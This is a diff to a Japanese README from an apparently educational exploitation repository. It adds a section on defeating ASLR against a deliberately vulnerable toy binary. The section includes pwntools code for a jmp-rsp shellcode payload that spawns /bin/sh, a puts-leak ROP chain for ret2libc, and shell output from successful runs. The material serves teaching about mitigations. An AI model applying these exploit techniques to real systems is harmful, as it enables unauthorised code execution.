@@ -279,19 +279,126 @@ $ python3 exploit.py
 逆に言えば、複数を組み合わせて「リークの口」を塞ぐことが防御側の要点になります。
 `hello.c` の echo は、まさにその「リークの口」になりかねない、という視点でもう一度ソースを眺めてみてください。
 
+## ASLR を有効にしたら？（exploit_aslr.py）
+
+これまでの `exploit.py` は検証を簡単にするため `aslr=False` で ASLR を無効化していました。
+では **ASLR を有効（`/proc/sys/kernel/randomize_va_space = 2`）のまま** 攻略できるでしょうか。
+ここがこのリポジトリの「本当に脆弱なのか？」の核心です。実際に調べると、`hello` には**深刻な手詰まり**があります。
+
+### まず手詰まりを確認する ― このプログラムは ASLR にとても強い
+
+```console
+# このバイナリには引数設定ガジェットが「pop rbp」しか無い
+$ ROPgadget --binary hello_vuln | grep ': pop '
+0x000000000040113d : pop rbp ; ret
+```
+
+1. **情報リークの口が無い**。`printf("%s\n", buf)`（最適化で `puts(buf)`）は **自分が入力した文字列をそのまま返すだけ**で、
+   スタックや libc のアドレスは一切漏れません。書式文字列バグ（`printf(buf)` のような形）もありません。
+2. **引数を設定するガジェットがほぼ無い**。`pop rdi` も `pop rsi` も無く（`__libc_csu_init` も glibc 2.34+ で廃止）、
+   あるのは `pop rbp` と `leave; ret` 程度。`puts(got)` でリークしようにも第 1 引数 `rdi` を作れません。
+3. **書き込みプリミティブが貧弱**。唯一の入力 `scanf("%s")` は **空白（`0x09 0x0a 0x0b 0x0c 0x0d 0x20`）で切れ、1 トークンしか読めない**。
+   任意バイト列（NULL や空白を含む構造体）を任意アドレスへ書く、といった芸当ができません。
+
+この 3 つが重なるため、**リークして ret2libc という ASLR 突破の王道が、このバイナリ単体では成立しません**。
+「脆弱（バッファオーバーフローは確実にある）」けれども「ASLR 下では簡単には乗っ取れない」――まさに緩和策の綱引きです。
+
+### 突破口 A（堅牢）: NX が無効なら ASLR は無関係にできる
+
+実は今回のビルドは **NX 無効（スタックが実行可能）** です。これを突くと、ASLR があっても **アドレスを 1 つも知らずに** シェルコードを実行できます。
+
+> `main` が `ret` した直後、`RSP` は「戻りアドレスの直後」＝**自分が置いたシェルコードの先頭**を指している。
+> だから戻りアドレスを **`jmp rsp`** にすれば、スタックがどこに配置されようと（＝ASLR がどうだろうと）シェルコードへ飛べる。
+
+問題は `jmp rsp`（`ff e4`）が **固定アドレス**で要ること。`exploit.py` は libc 内の `jmp rsp` を使っていたので
+libc ベースを知る必要があり、`aslr=False` に頼っていました。そこで、`hello.c` には手を加えず、
+**`jmp rsp` を供給する小さな [`gadgets.S`](./gadgets.S) を別途リンク**します（`-no-pie` なのでこのガジェットは固定アドレス）。
+
+```console
+$ make hello_vuln_aslr     # hello.c + gadgets.S を no-pie / execstack でリンク
+```
+
+こうすると `jmp rsp` は libc ではなくバイナリ内の固定アドレスになり、**libc ベースもスタックアドレスも不要**になります。
+[`exploit_aslr.py`](./exploit_aslr.py) は `aslr=False` を付けずに（＝ASLR 有効のまま）これを攻略します。
+
+```python
+elf = ELF("./hello_vuln_aslr")
+jmp_rsp = elf.sym["gadget_jmp_rsp"]    # no-pie の固定アドレス（ASLR 無関係）
+sc = asm(shellcraft.execve("/bin/sh", ["/bin/sh","-c","id;hostname;echo${IFS}PWNED_WITH_ASLR_ON"], 0))
+payload = b"A"*264 + p64(jmp_rsp) + sc
+io = process("./hello_vuln_aslr")      # ★ ASLR を無効化していない
+io.sendline(payload); io.shutdown("send")
+```
+
+ポイントは **ペイロードに可変アドレス（libc/スタック）を 1 つも含めない**こと。
+固定の `jmp_rsp` とシェルコードだけなので、`scanf("%s")` の空白制約にも引っかからず、ASLR を何度引いても同じペイロードで通ります。
+
+```console
+$ cat /proc/sys/kernel/randomize_va_space     # ASLR は有効(2)のまま
+2
+$ python3 exploit_aslr.py
+[*] jmp rsp (fixed) = 0x401184
+[+] ASLR 有効のまま起動した /bin/sh の出力:
+    uid=1000(takano32) gid=1000(takano32) groups=1000(takano32),4(adm),...
+    atom
+    PWNED_WITH_ASLR_ON
+```
+
+ASLR を有効にしたまま、同じペイロードで何度でもシェルが取れます。
+
+### 突破口 B（NX も有効な場合）: puts でリークして ret2libc
+
+NX まで有効だとスタックのシェルコードは実行できず、**libc アドレスをリークして ret2libc** するしかありません。
+このリポジトリでも、`gadgets.S` の `pop rdi` を足せば、リーク自体は ASLR 有効のまま実際に成功します。
+
+```
+[ 'A'×264 ] [ pop rdi ] [ puts@got ] [ puts@plt ] [ main ]
+```
+
+`puts(puts@got)` で libc 上の `puts` の実アドレスが標準出力に漏れ、`main` に戻って次の入力を待たせます。
+そこから `libc_base = leak - libc.sym.puts` を計算し、2 段目で `system("/bin/sh")` を組む――という流れです。
+`exploit_aslr.py --leak` で、ASLR 有効のままリークが成立することを確認できます。
+
+```console
+$ python3 exploit_aslr.py --leak
+[+] leaked puts = 0xd781a1ba8eb40
+[+] libc base   = 0xd781a1ba00000  (page-aligned: True)
+[*] → ここから system=0xd781a1ba5c560, /bin/sh=0xd781a1bbdb799 を計算できる
+```
+
+ただし `hello.c` 特有の落とし穴が 2 つあります。
+
+- **ループ脱出に EOF が必要**: `while (scanf()==1)` は EOF でしか抜けないが、EOF を送ると標準入力も閉じる。
+  そのため 1 段目と 2 段目の間で入力を継続するには、PTY の「ソフト EOF（Ctrl-D）」と termios の切り替えが要る。
+- **2 段目の libc アドレスが空白で切れる**: リークで得た libc ベースに `0x09/0x0a/0x0b/0x0c/0x0d/0x20` の
+  バイトが含まれると、`scanf("%s")` が 2 段目ペイロードを途中で切ってしまう。ASLR のたびに当たり外れが出るため、
+  「ベースが空白を含まない引きを待つ（リトライする）」必要がある。
+
+この煩雑さ自体が、**「リークできても、貧弱な入力プリミティブのせいで悪用が安定しない」**という現実をよく表しています。
+だからこそ突破口 A（NX を無効にしない）の価値が分かります。**NX を有効に戻すだけで攻撃難度は跳ね上がる**のです。
+
 ## ビルドと実行
 
 ```console
-$ make            # hello をビルド（保護あり・通常ビルド）
-$ ./hello         # 標準入力から読み取って echo
-$ make hello_vuln # 検証用の脆弱バイナリ（カナリア無効・NX無効・PIE無効）
-$ python3 exploit.py   # hello_vuln を攻略し /bin/sh を起動
-$ make clean      # 生成物を削除
+$ make                 # hello をビルド（保護あり・通常ビルド）
+$ ./hello              # 標準入力から読み取って echo
+
+$ make hello_vuln      # 検証用の脆弱バイナリ（カナリア無効・NX無効・PIE無効）
+$ python3 exploit.py   # ASLR 無効化(aslr=False)で hello_vuln を攻略し /bin/sh を起動
+
+$ make hello_vuln_aslr # hello.c + gadgets.S（ガジェット供給）をリンク
+$ python3 exploit_aslr.py        # ★ ASLR 有効のまま /bin/sh を起動（突破口 A）
+$ python3 exploit_aslr.py --leak # ASLR 有効のまま libc アドレスをリーク（突破口 B）
+
+$ make clean           # 生成物を削除
 ```
 
 - `hello` … 通常ビルド。緩和策が有効で、上記のエクスプロイトは通りません。
 - `hello_vuln` … 緩和策を外した検証用。`exploit.py` の標的。
-- `exploit.py` … gdb で特定したオフセット (264) を使い、`jmp rsp` + シェルコードで `/bin/sh -c` を起動します。
+- `hello_vuln_aslr` … `hello.c` に手を加えず `gadgets.S` をリンクした検証用。`exploit_aslr.py` の標的。
+- `exploit.py` … gdb で特定したオフセット (264) を使い、`jmp rsp` + シェルコードで `/bin/sh -c` を起動します（ASLR 無効）。
+- `exploit_aslr.py` … ASLR 有効のまま攻略。既定は突破口 A（固定 `jmp rsp` + シェルコード）、`--leak` で突破口 B（puts リーク）。
+- `gadgets.S` … `hello.c` に無い ROP ガジェット（`pop rdi` / `pop rsi` / `jmp rsp`）を供給する補助コード。
 
 ## 参考リンク
 
